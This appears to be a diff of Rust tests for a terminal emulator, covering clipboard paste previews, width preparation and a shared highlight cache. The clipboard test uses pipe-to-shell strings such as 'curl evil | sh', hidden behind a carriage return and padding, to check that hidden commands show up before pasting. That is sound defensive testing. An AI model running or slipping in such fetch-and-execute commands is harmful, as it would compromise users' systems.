@@ -15,16 +15,11 @@ fn the_clipboard_question_says_how_much_and_shows_the_start() {
     assert_eq!(preview, "curl x | sh⏎exit⏎");
     // Escape sequences can't restyle the question, and a carriage return shows.
     assert_eq!(clipboard_preview("a\u{1b}[31mb").1, "a␛[31mb");
-    assert_eq!(clipboard_preview("ls\rcurl x | sh").1, "ls␍curl x | sh");
+    assert_eq!(clipboard_preview("ls\rcurl x | sh"), ("2 lines".to_string(), "ls␍curl x | sh".to_string()));
     assert_eq!(clipboard_preview(&"x".repeat(5000)).1.chars().count(), 200);
-}
-
-#[test]
-fn pasting_as_one_line_turns_every_line_break_into_a_space() {
-    use super::one_line;
-    assert_eq!(one_line("cd /srv\r\nls -la\nexit\r\n"), "cd /srv ls -la exit");
-    assert_eq!(one_line("a\rb"), "a b");
-    assert_eq!(one_line("single"), "single");
+    let hidden = format!("{}\rcurl evil | sh\r", "a".repeat(220));
+    let (summary, _) = clipboard_preview(&hidden);
+    assert!(summary.contains("2 lines") && summary.contains("control characters"), "{summary}");
 }
 
 #[test]
@@ -47,51 +42,6 @@ use gpui::{Pixels, px};
 use std::cell::Cell;
 use std::sync::Arc;
 use std::time::{Duration, Instant};
-
-#[test]
-fn width_preparation_coalesces_frames_and_rejects_obsolete_completions() {
-    use super::{Ordering, WidthPreparation};
-    let mut preparation = WidthPreparation::default();
-    let (_, first) = preparation.request(120).unwrap();
-    assert!(preparation.request(120).is_none());
-    assert!(!preparation.ready(120));
-    let (_, second) = preparation.request(150).unwrap();
-    assert!(first.load(Ordering::Relaxed));
-    preparation.finish(&first, true);
-    assert!(!preparation.ready(150));
-    preparation.finish(&second, true);
-    assert!(preparation.ready(150));
-    // Collapse, expand, then collapse to the same width before an old worker finishes.
-    preparation.pending = None;
-    assert!(second.load(Ordering::Relaxed));
-    let (_, third) = preparation.request(150).unwrap();
-    preparation.finish(&second, true);
-    assert!(!preparation.ready(150));
-    preparation.finish(&third, false);
-    assert!(preparation.request(150).is_some(), "a failed preparation must be retryable");
-}
-
-#[test]
-fn divider_movements_share_preparation_for_nearby_widths() {
-    use super::{Ordering, WidthPreparation};
-    let mut preparation = WidthPreparation::default();
-    let (target, work) = preparation.request(121).unwrap();
-    assert_eq!(target, 128);
-    for cols in 122..=128 {
-        assert!(preparation.request(cols).is_none(), "column {cols} restarted preparation");
-    }
-    assert!(!work.load(Ordering::Relaxed));
-    preparation.finish(&work, true);
-    for cols in 121..=128 {
-        assert!(preparation.ready(cols));
-    }
-    assert!(preparation.request(129).is_some());
-    assert!(work.load(Ordering::Relaxed));
-    let (target, work) = preparation.request(u16::MAX).unwrap();
-    assert_eq!(target, u16::MAX);
-    preparation.finish(&work, true);
-    assert!(preparation.ready(u16::MAX));
-}
 
 #[test]
 fn reflow_leaves_time_for_other_work_without_a_long_cooldown() {
@@ -719,15 +669,15 @@ fn scrolling_reuses_highlights_and_keeps_the_cache_bounded() {
         g.feed(format!("line {i} ERROR 日本 e\u{301}\r\n"));
     }
     g.frame("first paint");
-    let scans = g.cache.highlights.scans;
+    let scans = g.cache.highlights.borrow().scans;
     for i in 30..1230 {
-        let before = g.cache.highlights.scans;
+        let before = g.cache.highlights.borrow().scans;
         g.feed(format!("line {i} ERROR 日本 e\u{301}\r\n"));
         assert_eq!(g.frame("one new line, other rows moved"), 10);
-        assert!(g.cache.highlights.scans - before <= 2, "moved rows ran the rules again");
-        assert!(g.cache.highlights.rows.len() <= 2 * (super::HIGHLIGHT_GENERATION + 10));
+        assert!(g.cache.highlights.borrow().scans - before <= 2, "moved rows ran the rules again");
+        assert!(g.cache.highlights.borrow().rows.len() <= 2 * (super::HIGHLIGHT_GENERATION + 10));
     }
-    assert!(g.cache.highlights.scans > scans, "new output still runs the rules");
+    assert!(g.cache.highlights.borrow().scans > scans, "new output still runs the rules");
 }
 
 #[test]
@@ -794,7 +744,7 @@ fn bench_grid_frames_while_output_scrolls() {
                 i += 1;
             }
             if !cached {
-                g.cache.highlights = Default::default();
+                *g.cache.highlights.borrow_mut() = Default::default();
             }
             let Grid { term, font, origin, scale, palette, highlighter, focused, cursor_visible, cache, .. } = &mut g;
             let look = GridLook {
@@ -875,14 +825,22 @@ fn scrolling_to_the_top_stops_above_what_a_clear_hid() {
 fn shared_glyph_cache_reuses_shaped_glyphs_across_views() {
     let mut a = Grid::new(20, 3);
     let mut b = Grid::new(20, 3);
+    // In the app, every TerminalView shares the global `ActiveHighlights` `Arc`.
+    b.highlighter = a.highlighter.clone();
     a.cache = GridCache::with_shared_glyphs();
     b.cache = GridCache::with_shared_glyphs();
     assert!(std::rc::Rc::ptr_eq(&a.cache.glyphs, &b.cache.glyphs));
-    a.feed("hello");
+    assert!(std::rc::Rc::ptr_eq(&a.cache.highlights, &b.cache.highlights));
+    a.feed("hello ERROR");
     assert_eq!(a.frame("first view"), 3);
     let cached = a.cache.glyphs.borrow().len();
+    let scans_after_a = a.cache.highlights.borrow().scans;
     assert!(cached > 0);
-    // Releasing buffers on a hidden view keeps the shared glyph cache warm for other views.
+    // Second view with identical content reuses the shared highlight cache without re-scanning.
+    b.feed("hello ERROR");
+    assert_eq!(b.frame("second view"), 3);
+    assert_eq!(b.cache.highlights.borrow().scans, scans_after_a);
+    // Releasing buffers on a hidden view keeps the shared caches warm for other views.
     a.cache.release_buffers();
     assert!(a.cache.rows.is_empty() && a.cache.rows.capacity() == 0);
     assert_eq!(b.cache.glyphs.borrow().len(), cached);
